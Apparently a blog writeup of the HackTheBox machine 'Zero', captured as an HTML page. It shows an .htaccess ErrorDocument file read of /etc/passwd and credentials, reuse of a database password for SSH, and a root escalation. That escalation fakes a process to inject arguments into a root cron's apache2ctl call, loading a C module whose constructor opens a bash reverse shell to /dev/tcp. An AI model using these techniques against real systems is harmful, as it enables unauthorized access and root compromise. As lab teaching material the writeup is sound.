@@ -1,0 +1,699 @@
+<!doctype html>
+<html lang="en" data-tema="oscuro">
+<head>
+<meta charset="utf-8"><base href="/"><script>history.replaceState(null, "", '/?lang=en#/post/zero'); document.querySelector("base").remove()</script><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Zero — HTB Writeup | b4rp</title>
+<meta name="description" content="A writable .htaccess allows reading arbitrary files on the server via the ErrorDocument directive, leaking database credentials that also work for SSH. A script that runs as root validates the Apache configuration using the command line of the running processes; by faking a process that matches the pattern and injecting an extra -d, you get apache2ctl to load your own configuration —and with it a malicious module— as root.">
+<meta property="og:type" content="article"><meta property="og:site_name" content="b4rp"><meta property="og:title" content="Zero — HTB Writeup"><meta property="og:description" content="A writable .htaccess allows reading arbitrary files on the server via the ErrorDocument directive, leaking database credentials that also work for SSH. A script that runs as root validates the Apache configuration using the command line of the running processes; by faking a process that matches the pattern and injecting an extra -d, you get apache2ctl to load your own configuration —and with it a malicious module— as root.">
+<meta property="og:url" content="https://b4rp.github.io/en/posts/zero/"><meta property="og:image" content="https://b4rp.github.io/contenido/img/zero/9f8375ee-8cf3-43a0-9dbf-8e40aa01f3e6.png"><meta name="twitter:card" content="summary_large_image">
+<link rel="canonical" href="https://b4rp.github.io/en/posts/zero/">
+<link rel="alternate" hreflang="es" href="https://b4rp.github.io/posts/zero/"><link rel="alternate" hreflang="en" href="https://b4rp.github.io/en/posts/zero/"><link rel="alternate" hreflang="x-default" href="https://b4rp.github.io/posts/zero/">
+<script type="application/ld+json">{"@context": "https://schema.org", "@type": "BlogPosting", "headline": "Zero — HTB Writeup", "description": "A writable .htaccess allows reading arbitrary files on the server via the ErrorDocument directive, leaking database credentials that also work for SSH. A script that runs as root validates the Apache configuration using the command line of the running processes; by faking a process that matches the pattern and injecting an extra -d, you get apache2ctl to load your own configuration —and with it a malicious module— as root.", "inLanguage": "en", "datePublished": "2026-12-26T08:00:00-03:00", "image": "https://b4rp.github.io/contenido/img/zero/9f8375ee-8cf3-43a0-9dbf-8e40aa01f3e6.png", "url": "https://b4rp.github.io/en/posts/zero/", "keywords": ["linux", "htaccess", "apache", "file-read", "apache-module", "apxs", "pspy", "privilege-escalation"], "author": {"@type": "Person", "name": "b4rp", "url": "https://b4rp.github.io/"}}</script>
+<link rel="alternate" type="application/atom+xml" title="b4rp" href="feed.xml">
+<link rel="icon" href="favicon.ico" sizes="32x32">
+<link rel="icon" type="image/svg+xml" href="icono.svg">
+<link rel="apple-touch-icon" href="apple-touch-icon.png">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Mono:wght@400;700&family=Space+Grotesk:wght@700&display=swap" media="print" onload="this.media='all'">
+<link rel="stylesheet" href="estilo.css?v=90">
+<link rel="stylesheet" href="extras.css?v=90">
+</head>
+<body>
+<canvas id="fondo" aria-hidden="true"></canvas>
+<div id="progreso" aria-hidden="true"></div>
+<header class="barra-sup"><div>
+  <a class="logo" href="#/"><i class="logo-ico" aria-hidden="true"><svg viewBox="0 0 48 48" width="38" height="38"><path fill="#2b2b31" stroke="var(--texto)" stroke-width="1.8" stroke-linejoin="round" d="M24 2C11.5 2 5.5 12.5 5.5 25c0 5 .5 8-2.5 13.5C8.5 44 15 46 24 46s15.5-2 21-7.5C42 33 42.5 30 42.5 25 42.5 12.5 36.5 2 24 2Z"/><path fill="#0b0b0d" d="M24 5.5C14 5.5 9 13.5 9 23.5c0 9 5.5 20 15 20s15-11 15-20c0-10-5-18-15-18Z"/><path fill="#e31e24" d="M24 7.5C15.5 7.5 11 14 11 22.5c0 5.5 1.4 9.8 4.3 13.2 2.6 3 5 5.8 8.7 5.8s6.1-2.8 8.7-5.8C35.6 32.3 37 28 37 22.5 37 14 32.5 7.5 24 7.5Z"/><path fill="#120203" d="M23.3 29.2C21 24.6 15.7 23.4 11.7 17c-1.7 5.8-.9 13 3.8 17.2 3.3-.6 6.4-2.2 7.8-5Z"/><path class="mirada" fill="#fff" d="M20.7 28.6c-1.7-2.7-5.2-3.9-7.3-7-.8 2.7-.3 7.6 2.7 10 1.9.2 4.3-.9 4.6-3Z"/><g transform="translate(48 0) scale(-1 1)"><path fill="#120203" d="M23.3 29.2C21 24.6 15.7 23.4 11.7 17c-1.7 5.8-.9 13 3.8 17.2 3.3-.6 6.4-2.2 7.8-5Z"/><path class="mirada" fill="#fff" d="M20.7 28.6c-1.7-2.7-5.2-3.9-7.3-7-.8 2.7-.3 7.6 2.7 10 1.9.2 4.3-.9 4.6-3Z"/></g></svg></i>b4rp</a>
+  <button id="menu" type="button" data-ia="menu" aria-label="Menú" aria-expanded="false"><i data-icono="menu"></i></button>
+  <nav id="nav"><a href="#/blog" data-i="nav.blog">Writeups</a><a href="#/proyectos" data-i="nav.proyectos">Proyectos</a><a href="#/about" data-i="nav.about">About</a></nav>
+  <button id="buscador" type="button" data-ia="buscar todo" aria-label="Buscar en todo el sitio" aria-haspopup="dialog"><i data-icono="lupa"></i><kbd>Ctrl K</kbd></button>
+  <button id="idioma" type="button" data-ia="idioma" aria-label="Cambiar idioma"><b data-l="es">ES</b><b data-l="en">EN</b></button>
+  <button id="tema" type="button" role="switch" data-ia="tema" aria-label="Cambiar tema" aria-checked="true"></button>
+</div></header>
+
+<div id="vista"><main class="pagina lectura"><div class="texto"><h1>Zero — HTB Writeup</h1><p class="entrada">A writable .htaccess allows reading arbitrary files on the server via the ErrorDocument directive, leaking database credentials that also work for SSH. A script that runs as root validates the Apache configuration using the command line of the running processes; by faking a process that matches the pattern and injecting an extra -d, you get apache2ctl to load your own configuration —and with it a malicious module— as root.</p><div class="cuerpo"><p>Zero is a Linux machine rated <strong>Insane</strong>. It exposes a hosting provider where anyone can generate an SFTP account to upload static HTML pages. The <code>.htaccess</code> in your own directory can be replaced, and that allows reading arbitrary files on the server with the <code>ErrorDocument</code> directive; this leaks some database credentials that also work for SSH. For root, a script that runs every minute validates the Apache configuration by taking the command line of the running processes: by faking a process that matches the pattern and injecting an extra <code>-d</code>, you can make <code>apache2ctl</code> load your own configuration —and with it a malicious module— as root.</p>
+
+<h2 id="s-enumeration">Enumeration</h2>
+
+<h3 id="s-nmap">Nmap</h3>
+
+<p>I start with a full port scan and then version detection on the ones that are open.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo </span>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sS</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-vvv</span> <span class="nt">-n</span> <span class="nt">-Pn</span> 10.129.234.62 <span class="nt">-oG</span> allports
+<span class="nb">sudo </span>nmap <span class="nt">-p22</span>,80 <span class="nt">-sCV</span> <span class="nt">-n</span> <span class="nt">-Pn</span> 10.129.234.62 <span class="nt">-oN</span> target
+</code></pre></div></div>
+
+<p>There are only two open ports: SSH and HTTP.</p>
+
+<pre><code class="language-text">PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.13 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   3072 85:7b:10:68:1b:90:b6:10:52:57:f1:a9:fd:18:eb:6c (RSA)
+|   256 2e:61:8d:35:14:d6:92:3a:71:74:f7:80:ba:76:21:f3 (ECDSA)
+|_  256 d0:8b:7d:83:72:24:9c:b7:8f:bf:78:f9:16:05:8b:d9 (ED25519)
+80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+|_http-methods: Supported Methods: OPTIONS HEAD GET POST
+|_http-server-header: Apache/2.4.41 (Ubuntu)
+|_http-title: Page moved.
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</code></pre>
+
+<div class="tabla"><table>
+  <thead>
+    <tr>
+      <th>Port</th>
+      <th>Service</th>
+      <th>Version</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td>22</td>
+      <td>SSH</td>
+      <td>OpenSSH 8.2p1 Ubuntu 4ubuntu0.13</td>
+    </tr>
+    <tr>
+      <td>80</td>
+      <td>HTTP</td>
+      <td>Apache httpd 2.4.41 (Ubuntu)</td>
+    </tr>
+  </tbody>
+</table></div>
+
+<p>The OpenSSH and Apache versions correspond to Ubuntu 20.04 (Focal). The title redirect (<code>Page moved.</code>) points to the <strong>zero.vl</strong> domain, so I add it to my <code>/etc/hosts</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">echo</span> <span class="s1">'10.129.234.62 zero.vl'</span> | <span class="nb">sudo tee</span> <span class="nt">-a</span> /etc/hosts
+</code></pre></div></div>
+
+<h3 id="s-port-80-zero-hosting">Port 80: Zero Hosting</h3>
+
+<p>The site is a fictitious hosting provider that offers uploading static pages over SFTP.</p>
+
+<p><img loading="lazy" src="contenido/img/zero/zero-01.webp" width="900" height="444" alt="Zero main page" /></p>
+
+<p>The <strong>Sign up today</strong> link goes to <code>/signup.php</code>, where the <strong>Request credentials</strong> button generates a random username and password (it deliberately takes about 15 seconds, to prevent abuse). In my case I get:</p>
+
+<ul>
+  <li>Username: <code>zro-422c0265</code></li>
+  <li>Password: <code>c9e49ecf</code></li>
+  <li>My page: <code>http://zero.vl/~zro-422c0265/</code></li>
+</ul>
+
+<p><img loading="lazy" src="contenido/img/zero/zero-02.webp" width="1313" height="733" alt="Credential generation in signup.php" /></p>
+
+<p>I review the rest of the site with <code>feroxbuster</code>, telling it the <code>.php</code> extension since I already know the application is PHP.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>feroxbuster <span class="nt">-u</span> http://zero.vl <span class="nt">-x</span> php <span class="nt">--dont-extract-links</span>
+</code></pre></div></div>
+
+<p>I find <code>/stats.php</code>, <code>/signup.php</code>, <code>/info.php</code> and an endpoint with a striking name, <code>/get-credentials-please-do-not-spam-this-thanks.php</code>. The <code>/stats.php</code> page shows service statistics (registered users, hosted pages, open sockets, system load), generated from PHP.</p>
+
+<p><img loading="lazy" src="contenido/img/zero/zero-03.webp" width="1273" height="704" alt="Statistics in stats.php" /></p>
+
+<p>The credential generator is just a static page with JavaScript that requests the data from that endpoint and displays it. The backend returns the username and password in the <code>X-Zero-Username</code> and <code>X-Zero-Password</code> headers; it is still not clear where the user is actually created.</p>
+
+<h3 id="s-port-22-sftp">Port 22: SFTP</h3>
+
+<p>With the generated credentials I first try whether I can open a shell over SSH, but the service only allows SFTP.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>sshpass <span class="nt">-p</span> <span class="s1">'c9e49ecf'</span> ssh zro-422c0265@zero.vl
+</code></pre></div></div>
+
+<pre><code class="language-text">PTY allocation request failed on channel 0
+This service allows sftp connections only.
+</code></pre>
+
+<p>So I connect over SFTP and check my directory.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>sshpass <span class="nt">-p</span> <span class="s1">'c9e49ecf'</span> sftp zro-422c0265@zero.vl
+</code></pre></div></div>
+
+<pre><code class="language-text">sftp&gt; ls -la
+drwxr-xr-x    3 root     root         4096 Dec 27 01:45 .
+drwxr-xr-x    3 root     root         4096 Dec 27 01:45 ..
+drwxr-xr-x    2 1003     1003         4096 Dec 27 01:45 public_html
+sftp&gt; cd public_html
+sftp&gt; ls -la
+drwxr-xr-x    2 1003     1003         4096 Dec 27 01:45 .
+drwxr-xr-x    3 root     root         4096 Dec 27 01:45 ..
+-rw-r--r--    1 root     root           49 Dec 27 01:45 .htaccess
+-rw-r--r--    1 1003     1003          349 Feb 15  2019 index.html
+</code></pre>
+
+<p>Inside <code>public_html</code> there are two files: the <code>index.html</code> served on my page and a <code>.htaccess</code>. I’m interested in the <code>.htaccess</code>: it belongs to <code>root</code>, but the directory that contains it is mine (<code>1003:1003</code>).</p>
+
+<p><img loading="lazy" src="contenido/img/zero/zero-04.webp" width="638" height="301" alt="public_html directory over SFTP" /></p>
+
+<p>The original <code>.htaccess</code> only adds a custom header with my username.</p>
+
+<div class="language-apache highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nc">Header</span> <span class="ss">always</span> <span class="ss">set</span> X-Zero-Customer 'zro-422c0265'
+</code></pre></div></div>
+
+<h2 id="s-exploitation-reading-files-with-htaccess">Exploitation: reading files with .htaccess</h2>
+
+<h3 id="s-first-attempts-executing-php">First attempts: executing PHP</h3>
+
+<p>The most obvious path would be to upload a PHP file and get execution. I upload a test file:</p>
+
+<div class="language-php highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">&lt;?php</span> <span class="k">echo</span> <span class="s2">"test"</span><span class="p">;</span> <span class="cp">?&gt;</span>
+</code></pre></div></div>
+
+<p>But the server returns the code as-is, without executing it: in this directory Apache does not process PHP.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl http://zero.vl/~zro-422c0265/test.php
+</code></pre></div></div>
+
+<pre><code class="language-text">&lt;?php echo "test"; ?&gt;
+</code></pre>
+
+<p>I try alternative extensions (<code>.php3</code>, <code>.php4</code>, <code>.php5</code>, <code>.phps</code>, <code>.inc</code>) in case any is mapped to the interpreter, with no luck. I also try to force the handler from the <code>.htaccess</code> by adding <code>AddHandler application/x-httpd-php .php</code>, but when I upload it over the original I get <code>Permission denied</code>: the file belongs to <code>root</code> and I can’t overwrite it.</p>
+
+<pre><code class="language-text">dest open "/public_html/.htaccess": Permission denied
+</code></pre>
+
+<p>Here is the key that opens the machine: even though I <strong>can’t overwrite</strong> the <code>.htaccess</code> (it belongs to root), I <strong>do own the directory</strong> <code>public_html</code>, and on Unix the permission to delete or rename a file depends on the directory that contains it, not on the file. So I can delete root’s <code>.htaccess</code> and upload one of my own in its place.</p>
+
+<pre><code class="language-text">sftp&gt; rm .htaccess
+Removing /public_html/.htaccess
+sftp&gt; put .htaccess
+Uploading .htaccess to /public_html/.htaccess
+</code></pre>
+
+<p>Forcing PHP execution still doesn’t work, but now I fully control the <code>.htaccess</code>, and that opens many more doors.</p>
+
+<h3 id="s-errordocument-to-read-files">ErrorDocument to read files</h3>
+
+<p>Apache’s <code>mod_headers</code> module allows using expressions with format specifiers, among them <code>%{file:...}</code>, which <strong>reads the contents of a file</strong>. The idea is to make Apache use that content as the error page. I replace my <code>.htaccess</code> with this:</p>
+
+<div class="language-apache highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nc">ErrorDocument</span> 404 %{file:/etc/passwd}
+</code></pre></div></div>
+
+<p>Now, when I request a path that doesn’t exist within my site, Apache responds with a 404 whose body is the specified file.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl http://zero.vl/~zro-422c0265/test
+</code></pre></div></div>
+
+<pre><code class="language-text">root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+...
+ubuntu:x:1000:1000:Ubuntu:/home/ubuntu:/bin/bash
+zroadmin:x:666:666::/home/zroadmin:/bin/bash
+_laurel:x:997:997::/var/log/laurel:/bin/false
+zro-422c0265:x:1003:1003::/home/zro-422c0265:/bin/false
+</code></pre>
+
+<p>I now have <strong>arbitrary file read</strong> as the web server user. I see two users with a shell that interest me: <code>zroadmin</code> (UID 666) and <code>ubuntu</code>.</p>
+
+<blockquote class="prompt-tip">
+  <p><strong>Header variant.</strong> <code>mod_headers</code> also processes <code>%{base64:...}</code>, so you can exfiltrate in a header instead of in the body of the 404: <code>Header always set X-Leak "expr=%{base64:%{file:/etc/passwd}}"</code>. The response carries the file in base64 and you only have to decode it. To first confirm that the server evaluates expressions, a <code>Header set foo-checksum "expr=%{md5:foo}"</code> works. I went with the <code>ErrorDocument</code> route.</p>
+</blockquote>
+
+<h3 id="s-automating-the-reads">Automating the reads</h3>
+
+<p>Uploading the <code>.htaccess</code> by hand for each file is tedious, so I automate it with a small Python script (<code>file_read.py</code>, in Appendix A). It rewrites the <code>.htaccess</code> with the requested path, uploads it over SFTP and makes a request to a non-existent path to force the 404 and return the content to me.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>./file_read.py <span class="nt">--url</span> <span class="s1">'http://zero.vl/~zro-422c0265'</span> <span class="nt">-u</span> zro-422c0265 <span class="nt">-p</span> c9e49ecf <span class="nt">-f</span> /etc/hostname
+</code></pre></div></div>
+
+<h3 id="s-from-file-read-to-credentials">From file read to credentials</h3>
+
+<p>With reading now comfortable, I go for the site’s code. First the Apache vhost to confirm the <code>DocumentRoot</code>:</p>
+
+<pre><code class="language-text">file: /etc/apache2/sites-enabled/000-default.conf
+</code></pre>
+
+<div class="language-apache highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nc">ServerAdmin</span> webmaster@zero.vl
+<span class="nc">DocumentRoot</span> /var/www/html
+<span class="nc">LogFormat</span> "%{X-Zero-Username}o %{X-Zero-Password}o" accounts
+<span class="nc">CustomLog</span> ${APACHE_LOG_DIR}/accounts.log accounts
+</code></pre></div></div>
+
+<p>The <code>DocumentRoot</code> is <code>/var/www/html</code>. I read the code of <code>stats.php</code>, which I saw talks to a database:</p>
+
+<pre><code class="language-text">file: /var/www/html/stats.php
+</code></pre>
+
+<div class="language-php highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">&lt;?php</span>
+<span class="nv">$mysqli</span> <span class="o">=</span> <span class="k">new</span> <span class="nc">mysqli</span><span class="p">(</span><span class="s2">"localhost"</span><span class="p">,</span> <span class="s2">"zroadmin"</span><span class="p">,</span> <span class="s2">"correct-horse-battery-staple"</span><span class="p">,</span> <span class="s2">"zro"</span><span class="p">);</span>
+<span class="nv">$result</span> <span class="o">=</span> <span class="nv">$mysqli</span><span class="o">-&gt;</span><span class="nf">query</span><span class="p">(</span><span class="s2">"SELECT * FROM stats LIMIT 1"</span><span class="p">);</span>
+<span class="mf">...</span>
+</code></pre></div></div>
+
+<p>There is no SQL injection (the query takes no user input), but there are <strong>cleartext credentials</strong> for the database: <code>zroadmin : correct-horse-battery-staple</code> (the classic XKCD password).</p>
+
+<p><img loading="lazy" src="contenido/img/zero/zero-05.webp" width="819" height="253" alt="Leaked credentials in the stats.php code" /></p>
+
+<h2 id="s-access-as-zroadmin">Access as zroadmin</h2>
+
+<p>The database username matches the system user I saw in <code>/etc/passwd</code>, so I try those same credentials over SSH.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>sshpass <span class="nt">-p</span> <span class="s1">'correct-horse-battery-staple'</span> ssh zroadmin@zero.vl
+</code></pre></div></div>
+
+<pre><code class="language-text">Welcome to Ubuntu 20.04.6 LTS (GNU/Linux 5.15.0-1084-aws x86_64)
+zroadmin@zero:~$ id
+uid=666(zroadmin) gid=666(zroadmin) groups=666(zroadmin)
+</code></pre>
+
+<p>It works. The user flag is in <code>/home/zroadmin/user.txt</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /home/zroadmin/user.txt
+</code></pre></div></div>
+
+<p><img loading="lazy" src="contenido/img/zero/zero-06.webp" width="531" height="126" alt="Shell as zroadmin and user flag" /></p>
+
+<h2 id="s-privilege-escalation">Privilege escalation</h2>
+
+<h3 id="s-enumeration-with-pspy">Enumeration with pspy</h3>
+
+<p><code>zroadmin</code> has no <code>sudo</code> permissions and its home directory only has the default files. To see what happens underneath, I upload <code>pspy64</code> (it monitors processes without being root) and run it.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>wget http://10.10.15.228/pspy64 <span class="nt">-O</span> /tmp/pspy64
+<span class="nb">chmod</span> +x /tmp/pspy64
+/tmp/pspy64
+</code></pre></div></div>
+
+<p>I see that <strong>root runs every minute</strong> a script called <code>zro.web-confcheck</code>, among other maintenance tasks.</p>
+
+<pre><code class="language-text">2025/08/22 21:21:12 CMD: UID=0  PID=10067  | /usr/bin/bash /usr/local/bin/zro.web-confcheck
+</code></pre>
+
+<p><img loading="lazy" src="contenido/img/zero/zero-07.webp" width="1339" height="616" alt="pspy shows zro.web-confcheck running as root" /></p>
+
+<h3 id="s-the-zroweb-confcheck-script">The zro.web-confcheck script</h3>
+
+<p>I read it. It’s 14 lines:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c">#!/usr/bin/bash</span>
+<span class="nv">RET</span><span class="o">=</span>0
+<span class="k">while </span><span class="nb">read </span>pid _cmd <span class="p">;</span> <span class="k">do</span>
+        <span class="c"># Replace apache2 with apache2ctl and add -t for test</span>
+        <span class="nv">cmd</span><span class="o">=</span><span class="s2">"</span><span class="k">${</span><span class="nv">_cmd</span><span class="p">/apache2/apache2ctl</span><span class="k">}</span><span class="s2"> -t"</span>
+        <span class="nv">$cmd</span> <span class="o">&gt;</span>/dev/null 2&gt;&amp;1
+        <span class="nv">RET</span><span class="o">=</span><span class="nv">$?</span>
+<span class="k">done</span> <span class="o">&lt;&lt;&lt;</span> <span class="si">$(</span>/usr/bin/pgrep <span class="nt">-lfa</span> <span class="s2">"^/opt/zroweb/sbin/apache2.-k.start.-d./opt/zroweb/conf"</span><span class="si">)</span>
+<span class="k">if</span> <span class="o">[[</span> <span class="nv">$RET</span> <span class="nt">-eq</span> 0 <span class="o">]]</span> <span class="p">;</span> <span class="k">then
+        </span><span class="nb">echo</span> <span class="s1">'Configuration correct. \o/'</span>
+<span class="k">else
+        </span><span class="nb">echo</span> <span class="s1">'Configuration broken. Please fix immediately!'</span> <span class="o">&gt;</span>&amp;2
+<span class="k">fi
+</span><span class="nb">exit</span> <span class="nv">$RET</span>
+</code></pre></div></div>
+
+<p>I break it down, because the whole vector is here:</p>
+
+<ul>
+  <li><code>pgrep -lfa "^/opt/zroweb/sbin/apache2.-k.start.-d./opt/zroweb/conf"</code> looks for processes whose <strong>full command line</strong> (<code>-f</code>) starts with that pattern. The <code>.</code> in the regular expression act as wildcards, so they match the real spaces. <code>-l</code> and <code>-a</code> make it return the PID and the full command line.</li>
+  <li>For each matching process, the script replaces <code>apache2</code> with <code>apache2ctl</code> in that string and appends <code>-t</code> at the end.</li>
+  <li>Then it runs that command <strong>as root</strong>, directly (<code>$cmd</code>), with no quoting or validation.</li>
+</ul>
+
+<p>The consequence: if I get a process to exist whose command line matches the <code>pgrep</code> pattern, root will run <code>apache2ctl</code> with the arguments I placed on that line. I need two pieces: <strong>create a process with an arbitrary command line</strong> and <strong>find an <code>apache2ctl</code> argument that gives me something useful</strong>.</p>
+
+<h3 id="s-primitive-1-faking-a-processs-command-line">Primitive 1: faking a process’s command line</h3>
+
+<p>To make a process appear in the list with the name I want, I use the <code>execv</code> call, which replaces the current process with another and lets me define both the binary and the full <code>argv</code> (including <code>argv[0]</code>, the “name”). I launch <code>/bin/sleep</code> but make the pattern’s text show up in the process list:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">os</span>
+<span class="n">os</span><span class="p">.</span><span class="nf">execv</span><span class="p">(</span><span class="sh">'</span><span class="s">/bin/sleep</span><span class="sh">'</span><span class="p">,</span> <span class="p">[</span><span class="sh">'</span><span class="s">/opt/zroweb/sbin/apache2 -k start -d /opt/zroweb/conf -d /dev/shm/module -c</span><span class="sh">'</span><span class="p">,</span> <span class="sh">"</span><span class="s">223</span><span class="sh">"</span><span class="p">])</span>
+</code></pre></div></div>
+
+<p>While that <code>sleep</code> is alive, I check that the script’s <code>pgrep</code> detects it:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>/usr/bin/pgrep <span class="nt">-lfa</span> <span class="s2">"^/opt/zroweb/sbin/apache2.-k.start.-d./opt/zroweb/conf"</span>
+</code></pre></div></div>
+
+<pre><code class="language-text">3883 /opt/zroweb/sbin/apache2 -k start -d /opt/zroweb/conf -d /dev/shm/module -c 223
+</code></pre>
+
+<blockquote class="prompt-tip">
+  <p>The <code>223</code> (the seconds <code>sleep</code> sleeps) would be left dangling at the end of the line and would break the execution of <code>apache2ctl</code>. I “absorb” it by ending my string in <code>-c</code>: that way <code>apache2ctl</code> interprets <code>223</code> as the argument to <code>-c</code> (which processes a configuration directive) instead of as an invalid parameter.</p>
+</blockquote>
+
+<h3 id="s-primitive-2-repeated--d-in-apache2ctl">Primitive 2: repeated -d in apache2ctl</h3>
+
+<p><code>apache2ctl</code> accepts <code>-d &lt;directory&gt;</code> to indicate where the configuration is. The key detail is that, if passed <strong>several times, only the last one counts</strong>. The script already sets <code>-d /opt/zroweb/conf</code>, but since I control the end of the line, I add a second <code>-d</code> pointing to a directory of mine. Also, with <code>-t</code> (which the script adds) Apache <strong>loads the modules</strong> to validate the syntax. <code>apache2ctl</code> looks for an <code>apache2.conf</code> inside the directory I give it with <code>-d</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>apache2ctl <span class="nt">-d</span> /etc/apache2/ <span class="nt">-d</span> /dev/shm <span class="nt">-t</span>
+</code></pre></div></div>
+
+<pre><code class="language-text">apache2: Could not open configuration file /dev/shm/apache2.conf: No such file or directory
+</code></pre>
+
+<p>The error confirms both things: it uses the <strong>last</strong> <code>-d</code> and expects an <code>apache2.conf</code> there.</p>
+
+<h3 id="s-command-injection-attempt-fails">Command injection attempt (fails)</h3>
+
+<p>Before setting up the malicious configuration, I rule out the “easy” path. I can’t chain commands with <code>;</code>, <code>&amp;</code> or <code>|</code>, nor use subshells with <code>$(...)</code> or backticks, because the script <strong>doesn’t invoke a shell</strong>: it runs <code>$cmd</code> directly, with the arguments already expanded. Any metacharacter is treated as text, not as shell syntax.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">test</span><span class="o">=</span><span class="s2">"id; id"</span><span class="p">;</span> <span class="nv">$test</span>
+</code></pre></div></div>
+
+<pre><code class="language-text">Command 'id;' not found, did you mean: ...
+</code></pre>
+
+<p>So the path is through Apache’s own configuration.</p>
+
+<h3 id="s-root-shell-with-a-malicious-module">Root shell with a malicious module</h3>
+
+<p>When <code>apache2ctl -t</code> validates the configuration, it <strong>actually loads the modules</strong> indicated with <code>LoadModule</code>. If I write an Apache module whose constructor runs a command, that command will run as root as soon as the cron validates my configuration.</p>
+
+<p>First the module’s code. The trick is in the <code>constructor</code> attribute, which makes the function run when the library is loaded, even before Apache uses it. Instead of copying a SUID <code>bash</code>, I ask directly for a reverse shell back to my machine:</p>
+
+<div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">#include</span> <span class="cpf">"httpd.h"</span><span class="cp">
+#include</span> <span class="cpf">"http_config.h"</span><span class="cp">
+#include</span> <span class="cpf">"http_protocol.h"</span><span class="cp">
+#include</span> <span class="cpf">"ap_config.h"</span><span class="cp">
+</span>
+<span class="k">static</span> <span class="kt">void</span> <span class="nf">myinit</span><span class="p">()</span> <span class="p">{</span>
+    <span class="n">system</span><span class="p">(</span><span class="s">"bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.15.228/1337 0&gt;&amp;1'"</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="n">__attribute__</span><span class="p">((</span><span class="n">constructor</span><span class="p">))</span>
+<span class="k">static</span> <span class="kt">void</span> <span class="nf">_init</span><span class="p">()</span> <span class="p">{</span> <span class="n">myinit</span><span class="p">();</span> <span class="p">}</span>
+
+<span class="n">module</span> <span class="n">AP_MODULE_DECLARE_DATA</span> <span class="n">tecojo_module</span> <span class="o">=</span> <span class="p">{</span>
+    <span class="n">STANDARD20_MODULE_STUFF</span><span class="p">,</span>
+    <span class="nb">NULL</span><span class="p">,</span> <span class="nb">NULL</span><span class="p">,</span> <span class="nb">NULL</span><span class="p">,</span> <span class="nb">NULL</span><span class="p">,</span> <span class="nb">NULL</span><span class="p">,</span> <span class="nb">NULL</span>
+<span class="p">};</span>
+</code></pre></div></div>
+
+<p>I compile it with <code>apxs</code>, Apache’s tool for building modules, which resolves the header paths on its own. I work in <code>/dev/shm</code>, which is writable and lives in memory:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cd</span> /dev/shm
+apxs <span class="nt">-c</span> tecojo.c
+</code></pre></div></div>
+
+<p>I get <code>.libs/tecojo.so</code>. I set up the configuration directory that will load the module:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">mkdir</span> <span class="nt">-p</span> /dev/shm/module/modules/
+<span class="nb">cp</span> .libs/tecojo.so /dev/shm/module/modules/
+<span class="nb">echo</span> <span class="s1">'LoadModule tecojo_module modules/tecojo.so'</span> <span class="o">&gt;</span> /dev/shm/module/apache2.conf
+</code></pre></div></div>
+
+<p><img loading="lazy" src="contenido/img/zero/zero-10.webp" width="1884" height="249" alt="Module compiled with apxs" /></p>
+
+<p>I leave a listener waiting on port 1337 and launch the fake process pointing the second <code>-d</code> at <code>/dev/shm/module</code>:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nc <span class="nt">-nvlp</span> 1337
+</code></pre></div></div>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">os</span>
+<span class="n">os</span><span class="p">.</span><span class="nf">execv</span><span class="p">(</span><span class="sh">'</span><span class="s">/bin/sleep</span><span class="sh">'</span><span class="p">,</span> <span class="p">[</span><span class="sh">'</span><span class="s">/opt/zroweb/sbin/apache2 -k start -d /opt/zroweb/conf -d /dev/shm/module -c</span><span class="sh">'</span><span class="p">,</span> <span class="sh">"</span><span class="s">223</span><span class="sh">"</span><span class="p">])</span>
+</code></pre></div></div>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>python3 fake_process.py &amp;
+</code></pre></div></div>
+
